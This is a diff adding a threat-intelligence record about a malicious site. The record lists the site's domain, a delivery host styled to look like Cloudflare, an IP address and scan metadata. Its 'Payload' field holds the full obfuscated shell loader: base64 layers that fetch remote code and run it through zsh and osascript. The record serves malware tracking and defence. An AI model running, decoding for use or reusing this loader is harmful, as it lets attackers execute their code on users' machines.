@@ -1,5 +1,25 @@
 [
   {
+    "UrlDomain": "zee.ph",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "77.37.83.97"
+    ],
+    "Related": [
+      {
+        "Value": "https://cloflare-codes.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29945228",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "_391b=e6ade7;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC9mZTk4MjU2ZWZhMzhiYjE0MGU4OTRmMzQ2NzQzZDVkNzUyZGJlYzZiMTQ4YThkMTg3MDA1ZjlkYTU5ODg2NTkwJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxed1c1h055q0omll511xmk2",
+    "ScannedAt": "2026-12-08T07:10:50.754000+00:00"
+  },
+  {
     "UrlDomain": "evergreenhomes.in",
     "DeliveryUrl": [
       "worktogetherr.com"
